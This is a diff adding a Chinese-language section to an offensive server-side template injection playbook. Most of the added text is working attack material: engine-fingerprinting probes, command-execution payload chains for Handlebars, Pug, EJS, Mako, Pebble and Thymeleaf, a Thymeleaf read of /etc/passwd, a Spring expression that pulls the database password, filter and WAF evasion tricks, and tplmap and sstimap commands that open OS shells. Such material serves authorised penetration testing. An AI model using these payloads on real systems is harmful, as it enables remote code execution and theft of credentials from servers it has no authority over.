@@ -146,6 +146,90 @@ tplmap -u '<TARGET>/api/hello?name=*' --level 5 --os-shell --force-overwrite
 python3 tplmap.py -u '<TARGET>/api/hello?name=*' --data 'name=*' --level 5 --os-cmd 'id'
 ```
 
+### 补充：hunt-ssti 的可执行细节
+
+**盲测延时原语**：`{{range(99999999)|join}}`（Jinja2，纯 CPU 耗时不依赖命令执行）——沙箱把 `os` 全封时仍能靠它判「模板真的在求值」。
+
+**`{{ }}` 被拦时换 tag 形态**：`{% print(7*7) %}`（Jinja2 的 print 语句）、`{%- if 1 -%}49{%- endif -%}`、`<#assign x=7*7>${x}`（FreeMarker 赋值替代 `${}`）。
+
+**Flask/Jinja2 的无引号 session 链**（`_get_data_for_json` 是常被漏的可达点）：
+
+```jinja2
+{{request|attr('application')|attr('__self__')|attr('_get_data_for_json')|attr('__self__')}}
+```
+
+**报错/头部指纹补充（target 卡 §一 的报错表之外）**
+
+| 观察 | 指向 |
+|---|---|
+| `Template '{{user_input}}' not found` | Twig（Symfony） |
+| `org.springframework.expression.spel` | Spring / Thymeleaf SpEL |
+| `Method __construct not found` / `Undefined variable: 7*7` | Smarty |
+| `X-Powered-By: Phusion Passenger` | Ruby ERB |
+
+**二次渲染点上的盲 SSTI（最常见真实场景）**：订单确认、找回密码、欢迎邮件、PDF/发票、CMS 预览。把 payload 塞进**用户名/收货地址/发票抬头**，触发一次邮件或导出，再在收到的那封信/那份 PDF 里看结果；HTTP 响应永远是干净的，别在页面上等回显。
+
+### 补充：offensive-ssti 的可执行细节
+
+**通用 polyglot 一发探测**：`${{<%[%'"}}%\`，再逐个语法收窄；`.NET Razor` 用 `@(7+7)`（回 `14`）——这张语法本卡 §3.1 矩阵里没有。
+
+**结构化判别（省掉反复试错的顺序）**
+
+```text
+{{7*7}} → 49?
+  {{7*'7'}} → 7777777 = Jinja2/Nunjucks（{{config}} 再收窄到 Flask）｜49 = Twig｜报错 = Handlebars
+  否 → ${7*7} → 49?
+        ${7*7} 有值 + 类引用 = Velocity｜${T(java.lang.Math).PI} 通过 = Thymeleaf｜<#assign x=1> 后引用生效 = FreeMarker｜报错含 "mako" = Mako
+        否 → <%=7*7%> → 49：报错含 erb = ERB，含 ejs = EJS
+             @(7+7) → 14 = Razor
+```
+
+**target 卡没列的几个引擎链**
+
+```javascript
+// Handlebars（构造链，注意全文很长，走 POST body）
+{{#with "s" as |string|}}{{#with "e"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push "return require('child_process').execSync('id')"}}{{this.pop}}{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}
+// Pug
+- var x = global.process.mainModule.require('child_process').execSync('id').toString()
+p= x
+// EJS 通过视图选项注入（不改模板文本，改引擎选项）
+{"settings":{"view options":{"outputFunctionName":"x;process.mainModule.require('child_process').execSync('id');s"}}}
+// Mako
+${self.module.cache.util.os.popen('id').read()}
+```
+
+```java
+// Pebble 反射链
+{% set cmd = 'id' %}{% set bytes = (1).TYPE.forName('java.lang.Runtime').methods[6].invoke(null,null).exec(cmd).inputStream.readAllBytes() %}{{ (1).TYPE.forName('java.lang.String').constructors[0].newInstance(bytes, 0, bytes.length) }}
+// Thymeleaf 的「路径段」注入形态（视图名在 path 里时）
+GET /page/__${T(java.lang.Runtime).getRuntime().exec('id')}__::.x
+GET /page/__${T(java.nio.file.Files).readAllLines(T(java.nio.file.Paths).get('/etc/passwd'))}__::.x
+// Spring bean 直读配置（比 RCE 更值钱）：${@environment.getProperty('spring.datasource.password')}
+```
+
+**字符受限时的构造法**（target §3.4 之外）
+
+```jinja2
+{{''|attr('__cla'~'ss__')}}            {{''|attr(['__cla','ss__']|join)}}      {{''['__cla'+'ss__']}}
+{{request|attr('\137\137class\137\137')}}                                    # 八进制写法
+{{()|attr(request.args.a)|attr(request.args.b)|last|attr(request.args.c)()}}   # ?a=__class__&b=__mro__&c=__subclasses__
+{{request|attr(request.args.getlist(request.args.l)|join)}}                    # ?l=a&a=_&a=_&a=class&a=_&a=_
+{{('sys'~'tem')('id')}}                                                        # Twig 侧同思路
+```
+**WAF 层四招**：参数拆分 `?a={{&b=7*7&c=}}`；HPP `?name={{7*7}}&name=safe`（后端取首个、WAF 取末个）；双 URL 编码 `%257B%257B7*7%257D%257D`；换行 `{{\n7*7\n}}` 让跨行正则失效。JSON 入口传 `application/json`（WAF 只查 form 编码时直接绕过）。
+
+**工具与目标发现**
+
+```bash
+tplmap.py -u 'https://<TARGET>/page?name=*' --os-cmd id        # -e jinja2 强制引擎；--os-shell 交互
+python3 sstimap.py -u 'https://<TARGET>/page?name=test' -C 'id'  # -S 起 shell，自动判引擎
+waybackurls https://<TARGET> | qsreplace 'ssti{{9*9}}' > fuzz.txt
+ffuf -u FUZZ -w fuzz.txt -replay-proxy http://127.0.0.1:8080/ -mr 'ssti81'   # 抓回显 81 的参数
+arjun -u https://<TARGET>/page --stable                                       # 找没出现在页面上的参数
+```
+
+**版本面**：Jinja2 `xmlattr` 绕过 CVE-2024-22195、Yeti RCE CVE-2024-46507；看到版本号先对一遍。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
